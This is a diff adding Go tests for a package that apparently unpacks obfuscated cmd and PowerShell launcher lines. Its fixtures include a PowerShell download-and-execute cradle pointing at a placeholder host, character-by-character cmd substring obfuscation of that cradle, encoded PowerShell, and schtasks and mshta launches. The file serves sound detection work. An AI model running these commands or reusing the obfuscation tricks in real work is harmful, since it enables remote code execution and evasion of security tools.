@@ -1,6 +1,7 @@
 package launch
 
 import (
+	"fmt"
 	"slices"
 	"strings"
 	"testing"
@@ -218,7 +219,7 @@ func TestOpenBudget(t *testing.T) {
 		t.Errorf("nothing was folded, but %d steps taken", r.Steps)
 	}
 	// The steps count also when the line turns out not to be a launcher.
-	if r, ok := Open(`cmd /c "set x=a&& powershell iex $env:x`+strings.Repeat(`& powershell iex $env:x`, 40)+`& `+strings.Repeat("(", 20), ps.DefaultBudget()); ok || r.Steps <= 0 {
+	if r, ok := Open(`cmd /v /c "set x='`+strings.Repeat("a", 100)+`'&& powershell iex $env:x !x!!x!!x!"`, ps.DefaultBudget()); ok || r.Steps <= 0 {
 		t.Errorf("Open: %+v %v", r, ok)
 	}
 }
@@ -291,4 +292,54 @@ func TestOpenVagueValues(t *testing.T) {
 		{`cmd /c "set f=%TEMP%\abc&& powershell iex $env:f"`, "cmd", list{`iex $env:f`}, list{`set f=%TEMP%\abc`}},
 		{`cmd /c "set f=%TEMP%\abc&& set g=%f%d&& powershell iex $env:g"`, "cmd", list{`iex $env:g`}, list{`set g=%TEMP%\abcd`}},
 	})
+}
+
+const alphabet = `abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789 -./:;()'$+_,`
+
+// spelled is text as references to single characters of the variable a.
+func spelled(text, mark string) string {
+	var b strings.Builder
+	for _, c := range text {
+		fmt.Fprintf(&b, "%sa:~%d,1%s", mark, strings.IndexRune(alphabet, c), mark)
+	}
+	return b.String()
+}
+
+// Scripts picked from an alphabet, a character at a time.
+func TestOpenAlphabet(t *testing.T) {
+	const pay = `IEX (New-Object Net.WebClient).DownloadString('http://example.com/dos')`
+	for _, n := range []int{1, 5, 28} {
+		text := strings.Repeat(pay+";", n)[:n*len(pay)]
+		for _, a := range []string{alphabet, alphabet + `{}[]~#@?=*`, alphabet + `äöü`} {
+			set := `set a=` + a + `&& `
+			checkOpen(t, []openCase{
+				{`cmd /c "` + set + `call ` + spelled(`powershell -c `+text, "%") + `"`, "cmd", list{text}, list{`set a=` + a}},
+				{`cmd /c "` + set + `call powershell -c ` + spelled(text, "%") + `"`, "cmd", list{text}, list{`set a=` + a}},
+				{`cmd /v /c "` + set + `powershell -c ` + spelled(text, "!") + `"`, "cmd", list{text}, list{`set a=` + a}},
+				{`cmd /c "` + set + `call set b=` + spelled(text, "%") + `&& powershell iex $env:b"`, "var", list{text}, list{`set a=` + a}},
+			})
+		}
+	}
+}
+
+// Where a line asks for more text than there may be, what came before counts.
+func TestOpenKeepsWhatItRead(t *testing.T) {
+	b := enc("Get-Date")
+	grow := `set x=%x%%x%& set x=%x%%x%& set x=%x%%x%& set x=%x%%x%& set x=%x%%x%& set x=%x%%x%& set x=%x%%x%& set x=%x%%x%& set x=%x%%x%& set x=%x%%x%`
+	for _, c := range []struct{ in, rest string }{
+		{`cmd /c "powershell -enc ` + b + `& set x=iex 'aaaaaaaaaaaaaaaaaaaaaaaa'& ` + grow + `& schtasks /tr "powershell -enc ` + b + `""`, `schtasks /tr "powershell -enc ` + b + `"`},
+		{`cmd /c "powershell -enc ` + b + `& set x=iex 'aaaaaaaaaaaaaaaaaaaaaaaa'& (` + grow + `)& cmd /c foo & mshta b"`, `mshta b`},
+		{`cmd /c "powershell -enc ` + b + `& cmd /c (set x=iex 'aaaaaaaaaaaaaaaaaaaaaaaa'^& ` + strings.ReplaceAll(grow, "&", "^&") + `)& mshta b"`, `mshta b`},
+		{`cmd /c "powershell -enc ` + b + `& ` + strings.Repeat("(", 20) + ` mshta b"`, `mshta b`},
+	} {
+		r, ok := Open(c.in, ps.DefaultBudget())
+		rest := strings.Join(r.Rest, "\n")
+		if !ok || !slices.Equal(r.Scripts, list{"-enc " + b}) || !strings.Contains(rest, c.rest) {
+			t.Errorf("Open(%q)\n got %v %q rest %.900q", c.in, ok, r.Scripts, rest)
+		}
+		// The payload that a variable could no longer be filled in with.
+		if strings.Contains(c.in, "'aaaa") && !strings.Contains(rest, "'aaaaaaaaaaaaaaaaaaaaaaaa'") {
+			t.Errorf("Open(%q) lost the value of x: %.900q", c.in, rest)
+		}
+	}
 }
